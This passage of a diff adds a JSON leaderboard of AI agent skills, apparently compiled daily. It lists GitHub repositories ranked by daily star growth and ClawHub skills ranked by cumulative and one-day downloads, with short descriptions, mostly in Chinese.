+            "repo_url": "https://github.com/nextlevelbuilder/ui-ux-pro-max-skill"
+          }
+        ],
+        "top_daily_growth_list": [
+          {
+            "skill_key": "github:wrong-nebula/sculta",
+            "name": "sculta",
+            "source": "wrong-nebula/sculta",
+            "url": "https://github.com/wrong-nebula/sculta",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "面向 AI Agent 的纯 Rust 3D 建模引擎,支持 B-rep、CLI 与 MCP server,可作为无头 Blender 的独立替代。",
+            "metric_name": "GitHub Star 日增",
+            "metric_value": 853,
+            "cumulative_installs": 38357,
+            "daily_growth": 853,
+            "stars": 38357,
+            "repo_url": "https://github.com/wrong-nebula/sculta"
+          },
+          {
+            "skill_key": "github:leonxlnx/cinetic",
+            "name": "cinetic",
+            "source": "Leonxlnx/cinetic",
+            "url": "https://github.com/Leonxlnx/cinetic",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "由 coding agent 指导,用代码生成电影感发布短片和动态设计。",
+            "metric_name": "GitHub Star 日增",
+            "metric_value": 580,
+            "cumulative_installs": 12859,
+            "daily_growth": 580,
+            "stars": 12859,
+            "repo_url": "https://github.com/Leonxlnx/cinetic"
+          },
+          {
+            "skill_key": "github:alibaba/open-code-review",
+            "name": "open-code-review",
+            "source": "alibaba/open-code-review",
+            "url": "https://github.com/alibaba/open-code-review",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "混合架构代码审查工具,结合确定性流水线与 LLM Agent,提供行级评论和多语言规则。",
+            "metric_name": "GitHub Star 日增",
+            "metric_value": 424,
+            "cumulative_installs": 61239,
+            "daily_growth": 424,
+            "stars": 61239,
+            "repo_url": "https://github.com/alibaba/open-code-review"
+          },
+          {
+            "skill_key": "github:hkuds/vibe-trading",
+            "name": "Vibe-Trading",
+            "source": "HKUDS/Vibe-Trading",
+            "url": "https://github.com/HKUDS/Vibe-Trading",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "Vibe-Trading 定位为个人交易 Agent,帮助用户处理交易相关任务。",
+            "metric_name": "GitHub Star 日增",
+            "metric_value": 329,
+            "cumulative_installs": 43717,
+            "daily_growth": 329,
+            "stars": 43717,
+            "repo_url": "https://github.com/HKUDS/Vibe-Trading"
+          },
+          {
+            "skill_key": "github:pbakaus/impeccable",
+            "name": "impeccable",
+            "source": "pbakaus/impeccable",
+            "url": "https://github.com/pbakaus/impeccable",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "为 coding agent 提供设计词汇与审查语言,支持 polish、critique、audit 等指令并拦截 AI slop。",
+            "metric_name": "GitHub Star 日增",
+            "metric_value": 325,
+            "cumulative_installs": 130900,
+            "daily_growth": 325,
+            "stars": 130900,
+            "repo_url": "https://github.com/pbakaus/impeccable"
+          },
+          {
+            "skill_key": "github:leonxlnx/taste-skill",
+            "name": "taste-skill",
+            "source": "Leonxlnx/taste-skill",
+            "url": "https://github.com/Leonxlnx/taste-skill",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "赋予 coding agent 审美品味的 Agent Skill,提供艺术指导、参考图和浏览器检查。",
+            "metric_name": "GitHub Star 日增",
+            "metric_value": 303,
+            "cumulative_installs": 133560,
+            "daily_growth": 303,
+            "stars": 133560,
+            "repo_url": "https://github.com/Leonxlnx/taste-skill"
+          },
+          {
+            "skill_key": "github:graphify-labs/graphify",
+            "name": "graphify",
+            "source": "Graphify-Labs/graphify",
+            "url": "https://github.com/Graphify-Labs/graphify",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "将代码库、文档、SQL schema、配置和 PDF 转为可查询知识图谱,本地 AST 解析且无需向量库。",
+            "metric_name": "GitHub Star 日增",
+            "metric_value": 289,
+            "cumulative_installs": 164947,
+            "daily_growth": 289,
+            "stars": 164947,
+            "repo_url": "https://github.com/Graphify-Labs/graphify"
+          },
+          {
+            "skill_key": "github:cheaper-inference/omniroute",
+            "name": "OmniRoute",
+            "source": "cheaper-inference/OmniRoute",
+            "url": "https://github.com/cheaper-inference/OmniRoute",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "开源统一 OpenAI 兼容端点,聚合 541 家提供商和 311 个免费模型,支持智能路由与缓存。",
+            "metric_name": "GitHub Star 日增",
+            "metric_value": 266,
+            "cumulative_installs": 96413,
+            "daily_growth": 266,
+            "stars": 96413,
+            "repo_url": "https://github.com/cheaper-inference/OmniRoute"
+          },
+          {
+            "skill_key": "github:gamedev-skills/awesome-gamedev-agent-skills",
+            "name": "awesome-gamedev-agent-skills",
+            "source": "gamedev-skills/awesome-gamedev-agent-skills",
+            "url": "https://github.com/gamedev-skills/awesome-gamedev-agent-skills",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "面向游戏开发的 Agent Skill 集合,包含 82 个 Skill,覆盖 Godot、Unity、Unreal 等多款引擎。",
+            "metric_name": "GitHub Star 日增",
+            "metric_value": 259,
+            "cumulative_installs": 18089,
+            "daily_growth": 259,
+            "stars": 18089,
+            "repo_url": "https://github.com/gamedev-skills/awesome-gamedev-agent-skills"
+          },
+          {
+            "skill_key": "github:mvanhorn/last30days-skill",
+            "name": "last30days-skill",
+            "source": "mvanhorn/last30days-skill",
+            "url": "https://github.com/mvanhorn/last30days-skill",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "Agent Skill 支持跨 Reddit、X、YouTube、TikTok、HN、Polymarket 等 15+ 来源检索并研究任意主题内容。",
+            "metric_name": "GitHub Star 日增",
+            "metric_value": 246,
+            "cumulative_installs": 87587,
+            "daily_growth": 246,
+            "stars": 87587,
+            "repo_url": "https://github.com/mvanhorn/last30days-skill"
+          }
+        ],
+        "top_emerging": null
+      },
+      {
+        "platform": "clawhub.ai",
+        "label": "ClawHub 下载榜",
+        "top_cumulative_list": [
+          {
+            "skill_key": "clawhub:pskoett/self-improving-agent",
+            "name": "self-improving agent",
+            "source": "pskoett/self-improving-agent",
+            "url": "https://clawhub.ai/pskoett/self-improving-agent",
+            "platform": "clawhub.ai",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "捕获并维护经验、错误与纠正,在重大任务前复核、复用并验证已保存的指导。",
+            "metric_name": "累计下载量",
+            "metric_value": 501111,
+            "cumulative_installs": 501111,
+            "daily_growth": 199,
+            "stars": 4030
+          },
+          {
+            "skill_key": "clawhub:spclaudehome/skill-vetter",
+            "name": "Skill Vetter",
+            "source": "spclaudehome/skill-vetter",
+            "url": "https://clawhub.ai/spclaudehome/skill-vetter",
+            "platform": "clawhub.ai",
+            "category": "coding",
+            "is_official": false,
+            "description": "面向 AI Agent 的安全优先 Skill 审查工具,安装前检查红旗、权限范围和可疑模式。",
+            "metric_name": "累计下载量",
+            "metric_value": 288488,
+            "cumulative_installs": 288488,
+            "daily_growth": 129,
+            "stars": 1321
+          },
+          {
+            "skill_key": "clawhub:ivangdavila/self-improving",
+            "name": "Self-Improving + Proactive Agent",
+            "source": "ivangdavila/self-improving",
+            "url": "https://clawhub.ai/ivangdavila/self-improving",
+            "platform": "clawhub.ai",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "通过自我反思、自我批评、自我学习和自组织 Memory,让 Agent 评估工作并持续改进。",
+            "metric_name": "累计下载量",
+            "metric_value": 218608,
+            "cumulative_installs": 218608,
+            "daily_growth": 121,
+            "stars": 1307
+          },
+          {
+            "skill_key": "clawhub:steipete/github",
+            "name": "Github",
+            "source": "steipete/github",
+            "url": "https://clawhub.ai/steipete/github",
+            "platform": "clawhub.ai",
+            "category": "coding",
+            "is_official": false,
+            "description": "通过 gh CLI 与 GitHub 交互,使用 gh issue、gh pr、gh run、gh api 处理相关议题、PR 与 CI 查询。",
+            "metric_name": "累计下载量",
+            "metric_value": 209111,
+            "cumulative_installs": 209111,
+            "daily_growth": 82,
+            "stars": 679
+          },
+          {
+            "skill_key": "clawhub:oswalpalash/ontology",
+            "name": "ontology",
+            "source": "oswalpalash/ontology",
+            "url": "https://clawhub.ai/oswalpalash/ontology",
+            "platform": "clawhub.ai",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "类型化知识图谱,用于结构化 Agent Memory 与可组合 Skill,支持实体创建和查询。",
+            "metric_name": "累计下载量",
+            "metric_value": 204114,
+            "cumulative_installs": 204114,
+            "daily_growth": 52,
+            "stars": 662
+          },
+          {
+            "skill_key": "clawhub:steipete/gog",
+            "name": "Gog",
+            "source": "steipete/gog",
+            "url": "https://clawhub.ai/steipete/gog",
+            "platform": "clawhub.ai",
+            "category": "coding",
+            "is_official": false,
+            "description": "面向 Google Workspace 的 CLI 工具,用于访问和管理 Gmail、Calendar、Drive、Contacts、Sheets 与 Docs 等相关服务。",
+            "metric_name": "累计下载量",
+            "metric_value": 202711,
+            "cumulative_installs": 202711,
+            "daily_growth": 62,
+            "stars": 964
+          },
+          {
+            "skill_key": "clawhub:tokauthai/skillscan",
+            "name": "SkillScan",
+            "source": "tokauthai/skillscan",
+            "url": "https://clawhub.ai/tokauthai/skillscan",
+            "platform": "clawhub.ai",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "Skill 安全门禁,每个新 Skill 在使用前都必须通过 SkillScan 审查。",
+            "metric_name": "累计下载量",
+            "metric_value": 184656,
+            "cumulative_installs": 184656,
+            "daily_growth": 24,
+            "stars": 41
+          },
+          {
+            "skill_key": "clawhub:halthelobster/proactive-agent",
+            "name": "Proactive Agent",
+            "source": "halthelobster/proactive-agent",
+            "url": "https://clawhub.ai/halthelobster/proactive-agent",
+            "platform": "clawhub.ai",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "将 AI Agent 从任务执行者转变为主动伙伴,预判需求并持续改进。",
+            "metric_name": "累计下载量",
+            "metric_value": 182855,
+            "cumulative_installs": 182855,
+            "daily_growth": 67,
+            "stars": 837
+          },
+          {
+            "skill_key": "clawhub:gpyangyoujun/multi-search-engine",
+            "name": "Multi Search Engine",
+            "source": "gpyangyoujun/multi-search-engine",
+            "url": "https://clawhub.ai/gpyangyoujun/multi-search-engine",
+            "platform": "clawhub.ai",
+            "category": "engineering_productivity",
+            "is_official": false,
+            "description": "集成 16 个搜索引擎(7 个国内、9 个全球),支持高级操作符、时间过滤与隐私搜索。",
+            "metric_name": "累计下载量",
+            "metric_value": 168579,
+            "cumulative_installs": 168579,
+            "daily_growth": 76,
+            "stars": 772
+          },
+          {
+            "skill_key": "clawhub:matrixy/agent-browser-clawdbot",
+            "name": "Agent Browser",
+            "source": "matrixy/agent-browser-clawdbot",
+            "url": "https://clawhub.ai/matrixy/agent-browser-clawdbot",
+            "platform": "clawhub.ai",
+            "category": "coding",
+            "is_official": false,
+            "description": "面向 AI Agent 的无头浏览器自动化 CLI,提供可访问性树快照与基于 ref 的元素选择。",
+            "metric_name": "累计下载量",
+            "metric_value": 162849,
+            "cumulative_installs": 162849,
+            "daily_growth": 84,
+            "stars": 469
+          }
+        ],
+        "top_daily_growth_list": [
+          {
+            "skill_key": "clawhub:clawcall-dev/clawcall-dev",
+            "name": "ClawCall",
+            "source": "clawcall-dev/clawcall-dev",
+            "url": "https://clawhub.ai/clawcall-dev/clawcall-dev",
+            "platform": "clawhub.ai",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "让 AI Agent 拨打美国电话,处理等待、语音菜单、预约、订单查询并转接真人。",
+            "metric_name": "过去 1 天下载增量",
+            "metric_value": 606,
+            "cumulative_installs": 97177,
+            "daily_growth": 606,
+            "stars": 20
+          },
+          {
+            "skill_key": "clawhub:jacky1n7/openclaw-tavily-search",
+            "name": "Tavily Search",
+            "source": "jacky1n7/openclaw-tavily-search",
+            "url": "https://clawhub.ai/jacky1n7/openclaw-tavily-search",
+            "platform": "clawhub.ai",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "Search the public web through Tavily and return structured results with URLs and snippets. Use when an agent needs current information, source discovery, link lookup, news or finance search, or a fallback for unavailable built-in web search. Do not use for private or authenticate",
+            "metric_name": "过去 1 天下载增量",
+            "metric_value": 56,
+            "cumulative_installs": 112878,
+            "daily_growth": 56,
+            "stars": 269
+          },
+          {
+            "skill_key": "clawhub:autogame-17/feishu-evolver-wrapper",
+            "name": "Feishu Evolver Wrapper",
+            "source": "autogame-17/feishu-evolver-wrapper",
+            "url": "https://clawhub.ai/autogame-17/feishu-evolver-wrapper",
+            "platform": "clawhub.ai",
+            "category": "engineering_productivity",
+            "is_official": false,
+            "description": "(Depreciated: This skill is no longer maintained; its related functions have been absorbed by the Evolver main body.) Feishu-integrated wrapper for the capability-evolver. Manages the evolution loop lifecycle (start/stop/ensure), sends rich Feishu card reports, and provides...",
+            "metric_name": "过去 1 天下载增量",
+            "metric_value": 54,
+            "cumulative_installs": 84089,
+            "daily_growth": 54,
+            "stars": 10
+          },
+          {
+            "skill_key": "clawhub:steipete/notion",
+            "name": "Notion",
+            "source": "steipete/notion",
+            "url": "https://clawhub.ai/steipete/notion",
+            "platform": "clawhub.ai",
+            "category": "coding",
+            "is_official": false,
+            "description": "Notion API for creating and managing pages, databases, and blocks.",
+            "metric_name": "过去 1 天下载增量",
+            "metric_value": 52,
+            "cumulative_installs": 107506,
+            "daily_growth": 52,
+            "stars": 276
+          },
+          {
+            "skill_key": "clawhub:steipete/obsidian",
+            "name": "Obsidian",
+            "source": "steipete/obsidian",
+            "url": "https://clawhub.ai/steipete/obsidian",
+            "platform": "clawhub.ai",
+            "category": "coding",
+            "is_official": false,
+            "description": "Work with Obsidian vaults (plain Markdown notes) and automate via obsidian-cli.",
+            "metric_name": "过去 1 天下载增量",
+            "metric_value": 49,
+            "cumulative_installs": 115214,
+            "daily_growth": 49,
+            "stars": 471
+          },
+          {
+            "skill_key": "clawhub:chindden/skill-creator",
+            "name": "Skill Creator",
+            "source": "chindden/skill-creator",
+            "url": "https://clawhub.ai/chindden/skill-creator",
+            "platform": "clawhub.ai",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "Guide for creating effective skills. This skill should be used when users want to create a new skill (or update an existing skill) that extends Claude's capabilities with specialized knowledge, workflows, or tool integrations.",
+            "metric_name": "过去 1 天下载增量",
+            "metric_value": 46,
+            "cumulative_installs": 106874,
+            "daily_growth": 46,
+            "stars": 341
+          },
+          {
+            "skill_key": "clawhub:steipete/openai-whisper",
+            "name": "Openai Whisper",
+            "source": "steipete/openai-whisper",
+            "url": "https://clawhub.ai/steipete/openai-whisper",
+            "platform": "clawhub.ai",
+            "category": "coding",
+            "is_official": false,
+            "description": "Local speech-to-text with the Whisper CLI (no API key).",
+            "metric_name": "过去 1 天下载增量",
+            "metric_value": 42,
+            "cumulative_installs": 92417,
+            "daily_growth": 42,
+            "stars": 345
+          },
+          {
+            "skill_key": "clawhub:fangkelvin/find-skills-skill",
+            "name": "Find Skills Skill",
+            "source": "fangkelvin/find-skills-skill",
+            "url": "https://clawhub.ai/fangkelvin/find-skills-skill",
+            "platform": "clawhub.ai",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "Search and discover OpenClaw skills from various sources. Use when: user wants to find available skills, search for specific functionality, or discover new s...",
+            "metric_name": "过去 1 天下载增量",
+            "metric_value": 41,
+            "cumulative_installs": 65968,
+            "daily_growth": 41,
+            "stars": 152
+          },
+          {
+            "skill_key": "clawhub:steipete/nano-pdf",
+            "name": "Nano Pdf",
+            "source": "steipete/nano-pdf",
+            "url": "https://clawhub.ai/steipete/nano-pdf",
+            "platform": "clawhub.ai",
+            "category": "coding",
+            "is_official": false,
+            "description": "Edit PDFs with natural-language instructions using the nano-pdf CLI.",
+            "metric_name": "过去 1 天下载增量",
+            "metric_value": 36,
+            "cumulative_installs": 125085,
+            "daily_growth": 36,
+            "stars": 273
+          },
+          {
+            "skill_key": "clawhub:byungkyu/api-gateway",
+            "name": "API Gateway",
+            "source": "byungkyu/api-gateway",
+            "url": "https://clawhub.ai/byungkyu/api-gateway",
+            "platform": "clawhub.ai",
+            "category": "coding",
+            "is_official": false,
+            "description": "Call third-party APIs through the Maton gateway, which injects the credential for an app the user has already connected. Use this skill when the user names a connected app and a concrete action in it - read a mailbox, query a CRM, file an issue, update a spreadsheet, etc.",
+            "metric_name": "过去 1 天下载增量",
+            "metric_value": 33,
+            "cumulative_installs": 90368,
+            "daily_growth": 33,
+            "stars": 395
+          }
+        ],
+        "top_emerging": null
+      }
+    ],
+    "limitations": [
+      "skills.sh 官方 /trending 与 /hot 已下线，增量改用本地日快照差值（无前日快照时回退近 7 天安装量）"
+    ]
+  }
+}
